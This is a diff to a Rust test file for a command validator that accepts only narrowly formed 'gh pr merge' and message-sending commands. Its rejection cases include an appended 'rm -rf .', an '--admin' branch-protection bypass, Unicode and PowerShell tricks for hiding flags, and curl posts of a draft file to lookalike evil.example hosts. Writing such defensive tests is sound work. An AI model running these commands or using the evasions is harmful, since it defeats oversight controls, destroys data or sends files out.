@@ -18,7 +18,7 @@ fn message_args(command: &str) -> Value {
 fn a_merge_is_gh_pr_merge_of_one_pr_in_one_repo_with_safe_flags_only() {
     assert_eq!(parse_merge("gh pr merge 412 --repo nxsys/nxsys-backend --squash --delete-branch", false), Some(Merge { repo: "nxsys/nxsys-backend".into(), pr: 412, commit: None }));
     assert_eq!(parse_merge(&format!("gh pr merge 412 -R nxsys/nxsys-backend --match-head-commit {SHA}"), false).unwrap().commit.as_deref(), Some(SHA));
-    assert_eq!(parse_merge("gh pr merge --repo=a/b 7 --subject \"Fix tax bands\"", false).unwrap().pr, 7);
+    assert_eq!(parse_merge("gh pr merge --repo=a/b 7 --rebase", false).unwrap().pr, 7);
     for bad in [
         "gh pr merge 412 --squash",                                 // no repo: which one would it be
         "gh pr merge 412 --repo nxsys/nxsys-backend --admin",       // past branch protection
@@ -33,6 +33,11 @@ fn a_merge_is_gh_pr_merge_of_one_pr_in_one_repo_with_safe_flags_only() {
         "gh pr merge 412 --repo a/b --squash\nrm -rf .",
         "gh pr merge 412 --repo a/b --match-head-commit 0123456",   // a short sha
         "gh pr merge 412 --repo a/b --repo c/d",
+        "gh pr merge 412 --repo a/b --subject 'Fix tax bands'",     // free text: where a flag could hide
+        "gh pr merge 412 --repo a/b -t\u{a0}--admin",               // a blank bash does not split on
+        "gh pr merge 412 --repo a/b \u{2014}admin",                 // a dash a shell may read as -
+        "gh pr merge 412 --repo a/b\t--admin",
+        "gh pr merge '' 412 --repo a/b",                            // an empty word Windows PowerShell drops
         "gh pr merge 412 --repo ../b",
         "gh pr merge 412 --repo a/b --match-head-commit xyz",
         "gh pr view 412 --repo a/b",
@@ -41,6 +46,10 @@ fn a_merge_is_gh_pr_merge_of_one_pr_in_one_repo_with_safe_flags_only() {
     ] {
         assert_eq!(parse_merge(bad, false), None, "{bad}");
     }
+    for bad in ["gh pr merge 412 --repo a/b -s,--admin", "gh pr merge 412 --repo a/b --% --admin", "gh pr merge 412 --repo a/b @args", "gh pr merge 412 --repo \"a/b\"", "gh pr merge 412 --repo 'a/b\\'"] {
+        assert_eq!(parse_merge(bad, true), None, "PowerShell: {bad}");
+    }
+    assert!(parse_merge("gh pr merge 412 --repo a/b --squash", true).is_some(), "a plain merge in PowerShell");
 }
 
 #[test]
@@ -99,7 +108,9 @@ fn a_message_is_one_fixed_sender_reading_one_draft_file() {
         format!("gh pr comment 412 --repo a/b --body-file {DRAFT}"),
         format!("gh pr review 412 --repo a/b --comment --body-file {DRAFT}"),
         format!("gh issue comment 9 -R a/b -F '{DRAFT}'"),
-        format!("curl -sS -X POST -H 'Content-Type: application/json' https://hooks.slack.com/services/T0/B0/XX --data-binary @{DRAFT}"),
+        format!("curl -q -sS -X POST -H 'Content-Type: application/json' https://hooks.slack.com/services/T0/B0/XX --data-binary @{DRAFT}"),
+        format!("curl -q -X POST https://api.telegram.org/bot123:ABC-def/sendMessage -H 'Content-Type: application/json' --data-binary @{DRAFT}"),
+        format!("curl -q -X POST https://discord.com/api/webhooks/123456/tok_EN-x --data-binary @{DRAFT}"),
     ] {
         assert_eq!(message_draft(&sends, false).as_deref(), Ok(DRAFT), "{sends}");
     }
@@ -115,22 +126,30 @@ fn a_message_is_one_fixed_sender_reading_one_draft_file() {
         format!("gh pr comment 412 --repo a/b --body 'text' --body-file {DRAFT}"),
         format!("gh pr comment 412 --repo a/b --body-file {DRAFT} & ./build.sh"),
         format!("gh pr comment 412 --repo a/b --body-file {DRAFT}; ./build.sh"),
-        format!("curl -X POST https://example.com/hook --data-binary @{DRAFT}"),    // not a messaging service
-        format!("curl -X POST -H 'Authorization: Bearer xyz' https://hooks.slack.com/services/T0/B0/XX --data-binary @{DRAFT}"),
-        format!("curl -X POST https://hooks.slack.com/services/T0/B0/XX --data-binary @{DRAFT} -o /tmp/out"),
-        format!("curl -X POST https://hooks.slack.com/services/T0/B0/XX --data 'text=hi'"),
+        format!("curl -X POST https://hooks.slack.com/services/T0/B0/XX --data-binary @{DRAFT}"),  // no -q: ~/.curlrc
+        format!("curl -q -X POST https://example.com/hook --data-binary @{DRAFT}"),                // not a messaging service
+        format!("curl -q -X POST https://evil.example/hooks.slack.com/services/T0/B0/XX --data-binary @{DRAFT}"),
+        format!("curl -q -X POST https://hooks.slack.com.evil.example/services/T0/B0/XX --data-binary @{DRAFT}"),
+        format!("curl -q -X POST https://api.telegram.org/bot123:ABC/setWebhook --data-binary @{DRAFT}"), // not a message
+        format!("curl -q -X POST -H 'Authorization: Bearer xyz' https://hooks.slack.com/services/T0/B0/XX --data-binary @{DRAFT}"),
+        format!("curl -q -X POST https://hooks.slack.com/services/T0/B0/XX --data-binary @{DRAFT} -o /tmp/out"),
+        format!("curl -q -X POST https://hooks.slack.com/services/T0/B0/XX --data 'text=hi'"),
     ] {
         assert!(message_draft(&not, false).is_err(), "{not}");
     }
-    assert!(message_draft(&format!("curl -X POST https://hooks.slack.com/services/T0/B0/XX --data-binary @{DRAFT}"), true).is_err(), "PowerShell's curl is not curl");
+    assert!(message_draft(&format!("curl -q -X POST https://hooks.slack.com/services/T0/B0/XX --data-binary @{DRAFT}"), true).is_err(), "PowerShell's curl is not curl");
 }
 
 #[test]
-fn a_plain_command_has_no_shell_syntax_at_all() {
-    assert!(plain_command("gh pr merge 412 --repo a/b --subject \"Fix tax, bands\"", false));
+fn a_plain_command_is_a_few_ascii_characters_only() {
+    assert!(plain_command("gh pr merge 412 --repo a/b --squash", false));
+    assert!(plain_command("gh pr comment 1 --repo a/b --body-file 'C:/Users/me/my note.md'", false));
     assert!(plain_command("gh pr comment 1 --repo a/b --body-file C:\\Users\\me\\note.md", true), "a PowerShell path");
-    for not in ["a; b", "a & b", "a | b", "a > f", "a < f", "a $(b)", "a `b`", "a ${X}", "a\nb", "a *.md", "a ~/x", "a \\x"] {
+    for not in ["a; b", "a & b", "a | b", "a > f", "a < f", "a $(b)", "a `b`", "a ${X}", "a\nb", "a\tb", "a *.md", "a ~/x", "a \\x", "a,b", "a\u{a0}b", "a \u{2013}b", "a \u{201c}b\u{201d}", "a #b"] {
         assert!(!plain_command(not, false), "{not:?}");
+    }
+    for not in ["a,b", "a --% b", "a @b", "a \"b\""] {
+        assert!(!plain_command(not, true), "PowerShell: {not:?}");
     }
 }
 
